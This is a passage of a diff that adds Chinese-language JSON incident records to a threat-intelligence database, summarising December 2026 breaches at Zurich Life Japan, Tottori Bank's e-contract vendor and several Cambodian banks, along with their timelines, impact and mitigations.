+      "attack_method": "UNKNOWN",
+      "attack_vector": "攻击者于 2026 年 12 月 21 日 19 时至 22 日 15 时对客户门户「My Page/Z-Life」及代理店门户「Z-Navi」实施未授权访问。",
+      "related_cves": [],
+      "mitre_ttps": "",
+      "impact_scope": "1. 波及在保客户、已解约/期满客户、曾申请投保或索取资料者及寿险募集人，最多约 150 万件记录；\n2. 泄露保单号、姓名、出生日期、电话、地址、邮箱、客户编号及募集人代码/注册号，不含银行账户、信用卡、MyNumber 及健康信息。",
+      "iocs": "暂未公开技术 IOC，待官方后续通报。",
+      "detection_and_hunting": "1. 审查面向公网的保单门户与代理店系统的异常批量查询及接口越权访问日志；\n2. 排查 2026 年 12 月 21–22 日期间的非正常会话与数据导出。",
+      "summary": "日本苏黎世人寿于 2026 年 12 月 25 日发布第一报称，其客户网站「My Page/Z-Life」与代理店网站「Z-Navi」在 12 月 21 日晚至 22 日下午期间遭第三方未授权访问，最多 150 万件客户与保险募集人个人信息外泄。公司已关停两处线上平台，所有网络业务暂停但保险金赔付不受影响。",
+      "response_actions": "1. 12 月 22 日检出入侵后当日关停「My Page/Z-Life」及「Z-Navi」并切断互联网接入；\n2. 12 月 25 日发布官方致歉公告，待调查完成后向受影响客户逐一通知。",
+      "mitigation": "1. 暂停一切线上投保、给付金申请等互联网手续，改由电话渠道受理；\n2. 提醒客户警惕利用保单信息实施的定向诈骗。",
+      "official_url": "https://www.zurichlife.co.jp/aboutus/pressrelease/2026/20261225",
+      "references": [
+        "https://www.zurichlife.co.jp/aboutus/pressrelease/2026/20261225",
+        "https://www.itmedia.co.jp/news/article/2612/25/2000004408/"
+      ],
+      "incident_date": "2026-12-21",
+      "disclosed_date": "2026-12-25",
+      "timeline": [
+        {
+          "event_date": "2026-12-21",
+          "event_type": "INCIDENT",
+          "title": "系统开始遭受未授权访问",
+          "detail": "21 日 19 时至 22 日 15 时期间，攻击者非法访问客户与代理店门户数据。",
+          "source_url": "https://www.zurichlife.co.jp/aboutus/pressrelease/2026/20261225"
+        },
+        {
+          "event_date": "2026-12-22",
+          "event_type": "CONTAINMENT",
+          "title": "检测到入侵并关停两处线上系统",
+          "detail": "检测异常后关停「My Page/Z-Life」及「Z-Navi」并切断公网访问。",
+          "source_url": "https://www.zurichlife.co.jp/aboutus/pressrelease/2026/20261225"
+        },
+        {
+          "event_date": "2026-12-25",
+          "event_type": "DISCLOSED",
+          "title": "官方发布第一报确认最多 150 万件信息外泄",
+          "detail": "明确不含银行账户、信用卡号、MyNumber 及健康信息。",
+          "source_url": "https://www.itmedia.co.jp/news/article/2612/25/2000004408/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261225-TOTTORI-JP",
+      "title": "日本鸟取银行因外包商 Seiko Solutions 遭入侵致 171 家企业客户信息外泄",
+      "victim": "株式会社鸟取银行（Tottori Bank / 鳥取銀行，经 Seiko Solutions 波及）",
+      "industry": "银行业与电子签约服务",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "东亚（日本）",
+      "country_codes": [
+        "JP"
+      ],
+      "region_group": "ASIA_PACIFIC",
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因",
+      "severity": "MEDIUM",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "暂未披露 AI 工具参与迹象。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "泄露 171 家对公客户与联系人姓名、3 份合同 PDF 及 1 个邮箱，电子签约服务停摆",
+      "attack_method": "SUPPLY_CHAIN",
+      "attack_vector": "融资业务外包商 Seiko Solutions 运营的电子签约系统遭第三方未授权访问。",
+      "related_cves": [],
+      "mitre_ttps": "",
+      "impact_scope": "1. 涉及经营性贷款法人及个体户：171 家客户名称及经办人姓名、3 家合同 PDF 文件、1 个邮箱；\n2. 房贷等个人零售贷款客户未受影响。",
+      "iocs": "暂未公开技术 IOC。",
+      "detection_and_hunting": "1. 核查使用 Seiko Solutions 电子签约服务的其他金融机构是否存在同样的数据暴露；\n2. 审计外包商系统运维账号及文件下载记录。",
+      "summary": "日本鸟取银行于 2026 年 12 月 24 日公告称，其融资业务使用的「とりぎん電子契約サービス」外包商 Seiko Solutions 运营系统遭第三方未授权访问，导致 171 家对公客户与联系人姓名、3 份合同 PDF 数据及 1 个邮箱外泄。银行已对电子签约服务实施紧急停机维护。",
+      "response_actions": "1. 12 月 24 日发布官方 PDF 通报并说明泄露范围；\n2. 对「とりぎん電子契約サービス」实施紧急维护暂停服务。",
+      "mitigation": "1. 提醒对公客户警惕冒用银行或融资合同名义的钓鱼邮件；\n2. 配合 Seiko Solutions 排查同平台其他金融机构受影响范围。",
+      "official_url": "https://www.tottoribank.co.jp/oshirase/pdf/2026-12-24.pdf",
+      "references": [
+        "https://www.tottoribank.co.jp/oshirase/pdf/2026-12-24.pdf"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "鸟取银行通报电子签约外包商遭入侵并停服",
+          "detail": "确认 171 家对公客户名称及经办人姓名、3 份 PDF 与 1 个邮箱外泄，个人房贷未受波及。",
+          "source_url": "https://www.tottoribank.co.jp/oshirase/pdf/2026-12-24.pdf"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261225-NBC-KH",
+      "title": "柬埔寨多家商业银行 IT 系统遭黑客入侵盗转资金，央行紧急限制跨行转账额",
+      "victim": "柬埔寨多家商业银行（由柬埔寨国家银行 NBC 通报，具体银行名单未公开）",
+      "industry": "银行业与国家支付体系",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "东南亚（柬埔寨）",
+      "country_codes": [
+        "KH"
+      ],
+      "region_group": "ASIA_PACIFIC",
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "CRITICAL",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "暂未披露 AI 工具参与迹象。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "涉案银行名单与被盗资金总额尚未公布，全国跨机构 KHQR 单笔转账临时封顶 200 万瑞尔（约 500 美元）两周",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "攻击者入侵多家商业银行 IT 系统后控制客户账户，经跨行/支付机构共犯账户多层转移并在柜台取现。",
+      "related_cves": [],
+      "mitre_ttps": "",
+      "impact_scope": "1. 自 2026 年 12 月 25 日起至 2027 年 1 月 8 日，全国 KHQR 跨机构转账与支付临时单笔限额 200 万瑞尔（约 500 美元）；\n2. 央行确认核心 Bakong 与 KHQR 底层标准未被攻破，超额转账须赴线下柜台办理。",
+      "iocs": "暂未公开技术 IOC，待央行与警方联合调查。",
+      "detection_and_hunting": "1. 重点监测异常高频跨行小额转出与刚开户即收款提现的钱骡账户；\n2. 复核商业银行网银接口及内部运维通道鉴权日志。",
+      "summary": "柬埔寨国家银行（NBC）行长谢丝蕾于 2026 年 12 月 24 日公开证实，黑客已入侵多家柬埔寨商业银行 IT 系统并操控客户账户实施非法资金转移，资金经共犯账户流转后取现。央行宣布自 12 月 25 日起两周内对全国 KHQR 跨机构转账实施单笔 200 万瑞尔（约 500 美元）临时上限，并联同国家警察总署追踪被盗资金。",
+      "response_actions": "1. 宣布 2026 年 12 月 25 日至 2027 年 1 月 8 日临时限制 KHQR 跨行单笔交易上限为 200 万瑞尔（约 500 美元）；\n2. 联合国家警察总署追踪资金流向并警告出租/出售银行账户者承担法律责任。",
+      "mitigation": "1. 允许各银行按需全面暂停受影响的跨机构数字服务；\n2. 要求超过限额的大额转账转至物理柜台核验办理，争取两周时间升级异常交易识别机制。",
+      "official_url": "https://kiripost.com/stories/cybercriminals-infiltrated-several-cambodian-banks-it-systems-made-illegal-fund-transfers",
+      "references": [
+        "https://kiripost.com/stories/cybercriminals-infiltrated-several-cambodian-banks-it-systems-made-illegal-fund-transfers"
+      ],
+      "incident_date": "2026-12-24",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "柬埔寨央行行长证实多家商业银行 IT 系统遭入侵",
+          "detail": "确认黑客盗转客户资金并通过共犯账户取现，警方介入追踪。",
+          "source_url": "https://kiripost.com/stories/cybercriminals-infiltrated-several-cambodian-banks-it-systems-made-illegal-fund-transfers"
+        },
+        {
+          "event_date": "2026-12-25",
+          "event_type": "CONTAINMENT",
+          "title": "全国 KHQR 跨机构转账临时限额生效",
+          "detail": "单笔限额 200 万瑞尔（约 500 美元），持续至 2027 年 1 月 8 日。",
+          "source_url": "https://kiripost.com/stories/cybercriminals-infiltrated-several-cambodian-banks-it-systems-made-illegal-fund-transfers"
+        }
+      ]
+    }
+  ]
+}
